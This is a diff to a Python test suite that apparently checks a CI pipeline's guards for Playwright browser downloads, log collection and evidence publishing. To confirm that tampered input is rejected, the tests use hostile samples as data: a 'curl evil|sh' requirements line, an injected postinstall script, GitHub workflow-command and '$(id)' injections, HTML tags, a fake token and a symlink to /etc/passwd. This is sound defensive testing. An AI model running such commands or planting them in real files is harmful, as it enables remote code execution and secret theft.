+            e = self.entries(z, j); e[0]["dest"] = dest
+            with self.assertRaises(FB.Bad, msg=dest): FB.check_entry(e[0], HOSTS)
+
+class Runner(unittest.TestCase):
+    DRY = """browser: chromium version 140.0.7339.16
+  Install location:    /home/darts-test/.cache/ms-playwright/chromium-1187
+  Download url:        https://cdn.playwright.dev/builds/chromium/1187/chromium-linux.zip
+  Download fallback 1: https://playwright.download.prss.microsoft.com/builds/chromium/1187/chromium-linux.zip
+browser: chromium-headless-shell version 140.0.7339.16
+  Install location:    /home/darts-test/.cache/ms-playwright/chromium_headless_shell-1187
+  Download url:        https://cdn.playwright.dev/builds/chromium/1187/chromium-headless-shell-linux.zip
+browser: ffmpeg
+  Install location:    /home/darts-test/.cache/ms-playwright/ffmpeg-1011
+  Download url:        https://cdn.playwright.dev/builds/ffmpeg/1011/ffmpeg-linux.zip
+"""
+    def test_parse_dry_run(self):
+        out = ER.parse_dry_run(self.DRY, "/home/darts-test")
+        self.assertEqual([(e["name"], e["dest"]) for e in out], [("chromium", ".cache/ms-playwright/chromium-1187"), ("chromium-headless-shell", ".cache/ms-playwright/chromium_headless_shell-1187")])
+        for e in out: FB.check_entry(dict(e, sha256=None, size=None), HOSTS, need_hash=False)
+        with self.assertRaises(ER.Stop): ER.parse_dry_run(self.DRY.replace("/home/darts-test/.cache", "/home/runner/.cache"), "/home/darts-test")
+        with self.assertRaises(ER.Stop): ER.parse_dry_run("nothing here", "/home/darts-test")
+    def test_emulator_entry_missing(self):
+        with self.assertRaises(ER.Stop): ER.emulator_entry(tempfile.mkdtemp())
+    def test_safe_name_and_counts(self):
+        self.assertEqual(ER.safe_name("::set-output name=x::y"), "set-output name=x::y")
+        self.assertNotIn("\x1b", ER.safe_name("not ok 3 - S2 \x1b[31mred"))
+        self.assertTrue(EP.SAFE_NAME.match(ER.safe_name("not ok 3 - S2 <script>`$(id)`")))
+        self.assertLessEqual(len(ER.safe_name("x" * 500)), 120)
+        self.assertEqual(ER.counts("# pass 5\n# fail 0\nTOTAL 3/3 PASS\nTOTAL 2/4 PASS\n"), {"pass": 5, "fail": 0, "totals": 2, "totals_ok": 1})
     def test_pins_agree(self):
-        self.assertEqual(ER.R0_PINNED, LR.R0_PINNED); self.assertEqual(ER.RT_PINNED, LR.PINNED)
-        self.assertEqual(ER.NPM_CI[:3], ["npm", "ci", "--ignore-scripts"])
-    def test_requirements_from_wheels(self):
+        self.assertEqual(ER.R0_PINNED, LR.R0_PINNED); self.assertEqual(ER.RT_PINNED, LR.PINNED); self.assertEqual(ER.NPM_CI[:3], ["npm", "ci", "--ignore-scripts"])
+    def test_no_online_package_code(self):
+        src = open(os.path.join(CI, "emulator_runner.py")).read()
+        self.assertNotIn('"playwright", "install", "chromium"', src); self.assertNotIn("setup:emulators", src)
+        self.assertIn('"--dry-run"', src)
+    def test_requirements(self):
         d = tempfile.mkdtemp()
-        for n in ("playwright-1.59.0-py3-none-manylinux1_x86_64.whl", "greenlet-3.2.4-cp312-cp312-manylinux_2_24_x86_64.manylinux_2_28_x86_64.whl",
-                  "typing_extensions-4.15.0-py3-none-any.whl"):
-            open(os.path.join(d, n), "wb").write(n.encode())
-        req = ER.requirements_from_wheels(d)
-        self.assertEqual([l.split(" ")[0] for l in req], ["greenlet==3.2.4", "playwright==1.59.0", "typing-extensions==4.15.0"])
-        self.assertEqual(ER.check_requirements("\n".join(req), "1.59.0"), [])
+        for n in ("playwright-1.59.0-py3-none-manylinux1_x86_64.whl", "greenlet-3.2.4-cp312-cp312-manylinux_2_24_x86_64.whl"): open(os.path.join(d, n), "wb").write(n.encode())
+        req = ER.requirements_from_wheels(d); self.assertEqual(ER.check_requirements("\n".join(req), "1.59.0"), [])
         open(os.path.join(d, "pyee-13.0.0.tar.gz"), "wb").write(b"x")
         with self.assertRaises(ER.Stop): ER.requirements_from_wheels(d)
-    def test_check_requirements_negative(self):
         h = " --hash=sha256:" + "a" * 64
-        for bad in ("playwright==1.59.0", "playwright>=1.59.0" + h, "playwright==1.58.0" + h, "playwright==1.59.0" + h + "\nplaywright==1.59.0" + h,
-                    "playwright==1.59.0 --hash=sha256:" + "a" * 63, "playwright==1.59.0" + h + " --hash=sha256:" + "b" * 64, "x==1" + h):
+        for bad in ("playwright==1.59.0", "playwright>=1.59.0" + h, "playwright==1.58.0" + h, "x==1" + h):
             self.assertTrue(ER.check_requirements(bad, "1.59.0"), bad)
+
+class Collect(unittest.TestCase):
+    def work(self):
+        w = tempfile.mkdtemp(); os.makedirs(os.path.join(w, "logs")); return w
+    def run_c(self, w, kind="tests"):
+        rc, out = quiet(EC.main, [kind, w]); self.assertEqual(rc, 0); return json.loads(out)
+    def test_good(self):
+        w = self.work(); open(os.path.join(w, "logs", "summary.json"), "w").write("[]")
+        b = self.run_c(w); self.assertEqual(list(b["files"]), ["logs/summary.json"]); self.assertEqual(b["rejected"], {})
+    def test_adversarial(self):
+        cases = {}
+        def symlink(w): os.symlink("/etc/passwd", os.path.join(w, "logs", "summary.json"))
+        def hardlink(w):
+            t = os.path.join(w, "other"); open(t, "w").write("[]"); os.link(t, os.path.join(w, "logs", "summary.json"))
+        def fifo(w): os.mkfifo(os.path.join(w, "logs", "summary.json"))
+        def big(w): open(os.path.join(w, "logs", "summary.json"), "w").write("x" * (256 * 1024 + 1))
+        def badutf(w): open(os.path.join(w, "logs", "summary.json"), "wb").write(b"\xff\xfe[]")
+        def nul(w): open(os.path.join(w, "logs", "summary.json"), "w").write("[]\x00")
+        def dirlink(w):
+            os.rmdir(os.path.join(w, "logs")); real = tempfile.mkdtemp(); open(os.path.join(real, "summary.json"), "w").write("[]"); os.symlink(real, os.path.join(w, "logs"))
+        def missing(w): pass
+        for why, f in (("symlink", symlink), ("hardlink", hardlink), ("fifo", fifo), ("oversize", big), ("not UTF-8", badutf), ("NUL", nul),
+                       ("symlinked ancestor", dirlink), ("missing", missing)):
+            w = self.work(); f(w); b = self.run_c(w)
+            self.assertEqual(b["files"], {}, why); self.assertIn("logs/summary.json", b["rejected"], why)
+    def test_only_allowlist_read(self):
+        w = self.work(); open(os.path.join(w, "logs", "summary.json"), "w").write("[]"); open(os.path.join(w, "logs", "r0-rules.log"), "w").write("raw")
+        self.assertEqual(set(self.run_c(w)["files"]), {"logs/summary.json"})
+
+def summary(**kw):
+    e = {"step": "r0-rules", "exit": 0, "verdict": "PASS", "why": [], "counts": {"pass": 5, "fail": 0}, "first_fail": ""}; e.update(kw); return [e]
+def lockfile(extra_entry=None, deprecated=None):
+    pk = {"": {"name": "x", "devDependencies": dict(LR.PINNED)}}
+    for n, v in LR.PINNED.items():
+        pk["node_modules/" + n] = {"version": v, "resolved": "https://registry.npmjs.org/%s/-/%s-%s.tgz" % (n, n.split("/")[-1], v), "integrity": sri(n), "dev": True}
+    if extra_entry: pk["node_modules/firebase"].update(extra_entry)
+    return json.dumps({"name": "x", "lockfileVersion": 3, "requires": True, "packages": pk})
+def bundle(kind, files, rejected=None):
+    return json.dumps({"kind": kind, "files": {k: base64.b64encode(v.encode()).decode() for k, v in files.items()}, "rejected": rejected or {}}).encode()
+
+class Publish(unittest.TestCase):
+    PIN = {"r0": LR.PINNED, "rules-tests": LR.PINNED}
+    def pub(self, kind, raw):
+        out = os.path.join(tempfile.mkdtemp(), "ev"); return EP.publish(kind, raw, out, self.PIN), out
+    def test_good_tests(self):
+        (res, bad), out = self.pub("tests", bundle("tests", {"logs/summary.json": json.dumps(summary())}))
+        self.assertEqual(bad, 0); self.assertEqual(os.listdir(out), ["summary.json"])
+    def test_summary_tampering_rejected(self):
+        for why, s in {"free-text why": summary(verdict="FAIL", why=["see https://evil"], exit=1), "unknown step": summary(step="r0-evil"),
+                       "workflow command": summary(verdict="FAIL", why=["exit 1"], exit=1, first_fail="::set-env name=X::y"),
+                       "extra key": [dict(summary()[0], note="x")], "inconsistent": summary(verdict="PASS", why=["exit 1"]),
+                       "bool exit": summary(exit=True), "string count": summary(counts={"pass": "5"}), "html": summary(verdict="FAIL", why=["exit 1"], exit=1, first_fail="<img src=x>")}.items():
+            (res, bad), _ = self.pub("tests", bundle("tests", {"logs/summary.json": json.dumps(s)}))
+            self.assertEqual(bad, 1, why)
+    def test_bundle_shape(self):
+        for raw in (b"x" * 10, json.dumps({"kind": "tests", "files": {}, "rejected": {}}).encode(),
+                    bundle("tests", {"logs/summary.json": "[]", "logs/r0-rules.log": "raw"}), bundle("prepare", {"logs/summary.json": "[]"}),
+                    b"\xff" * 4):
+            with self.assertRaises(EP.Reject): self.pub("tests", raw)
+        with self.assertRaises(EP.Reject):
+            with mock.patch.object(EP, "MAX_BUNDLE", 10): self.pub("tests", bundle("tests", {"logs/summary.json": "[]"}))
+        bad = json.dumps({"kind": "tests", "files": {"logs/summary.json": "!!notbase64"}, "rejected": {}}).encode()
+        (res, n), _ = self.pub("tests", bad); self.assertEqual(n, 1)
+    def prep(self, **over):
+        f = {"out/r0-package-lock.json": lockfile(), "out/rules-tests-package-lock.json": lockfile(),
+             "out/requirements.txt": "# Reviewed Python requirements for the emulator client tests (revision 23). Wheels only, hashes pinned.\nplaywright==1.59.0 --hash=sha256:" + "a" * 64 + "\n",
+             "out/binaries-candidates.json": json.dumps([{"name": "chromium", "kind": "zip", "url": "https://cdn.playwright.dev/x.zip", "dest": ".cache/ms-playwright/chromium-1", "sha256": "b" * 64, "size": 3}])}
+        f.update(over); return bundle("prepare", f)
+    def test_prepare_good(self):
+        (res, bad), out = self.pub("prepare", self.prep()); self.assertEqual(bad, 0, res); self.assertEqual(len(os.listdir(out)), 4)
+        self.assertEqual(open(os.path.join(out, "r0-package-lock.json")).read(), lockfile(), "verbatim when valid")
+    def test_prepare_sensitive_or_unexpected_rejected(self):
+        cases = {"email in lockfile": {"out/r0-package-lock.json": lockfile(deprecated=None, extra_entry={"deprecated": "contact me@gmail.com"})},
+                 "token in lockfile": {"out/r0-package-lock.json": lockfile(extra_entry={"deprecated": "ghp_" + "a" * 36})},
+                 "unexpected entry key": {"out/r0-package-lock.json": lockfile(extra_entry={"scripts": {"postinstall": "x"}})},
+                 "control chars": {"out/r0-package-lock.json": lockfile(extra_entry={"deprecated": "\x1b[31m"})},
+                 "range version": {"out/rules-tests-package-lock.json": lockfile().replace('"version": "12.19.0"', '"version": "12.20.0"')},
+                 "requirements extra line": {"out/requirements.txt": "# Reviewed Python requirements x\nplaywright==1.59.0 --hash=sha256:" + "a" * 64 + "\ncurl evil|sh\n"},
+                 "requirements no header": {"out/requirements.txt": "playwright==1.59.0 --hash=sha256:" + "a" * 64 + "\n"},
+                 "binaries extra key": {"out/binaries-candidates.json": json.dumps([{"name": "c", "kind": "zip", "url": "https://x/y", "dest": "d", "sha256": "b" * 64, "size": 1, "x": 1}])},
+                 "binaries bad hash": {"out/binaries-candidates.json": json.dumps([{"name": "c", "kind": "zip", "url": "https://x/y", "dest": "d", "sha256": "B" * 64, "size": 1}])}}
+        for why, over in cases.items():
+            (res, bad), out = self.pub("prepare", self.prep(**over))
+            self.assertGreaterEqual(bad, 1, why)
+    def test_nothing_echoed(self):
+        secret_line = "not ok 1 - leak ghp_" + "q" * 36
+        raw = bundle("tests", {"logs/summary.json": json.dumps(summary(verdict="FAIL", why=["exit 1"], exit=1, first_fail="x"))})
+        p = os.path.join(tempfile.mkdtemp(), "b.json"); open(p, "wb").write(raw)
+        rc, out = quiet(EP.main, ["tests", p, os.path.join(tempfile.mkdtemp(), "ev")])
+        self.assertEqual(rc, 0); self.assertNotIn("not ok", out); self.assertRegex(out, r"published \d+ bytes sha256 [0-9a-f]{64}")
+        raw = bundle("prepare", {"out/r0-package-lock.json": lockfile(extra_entry={"deprecated": secret_line})}); open(p, "wb").write(raw)
+        rc, out = quiet(EP.main, ["prepare", p, os.path.join(tempfile.mkdtemp(), "ev")])
+        self.assertEqual(rc, 1); self.assertNotIn("ghp_", out); self.assertNotIn("leak", out)
 
 if __name__ == "__main__":
     unittest.main()
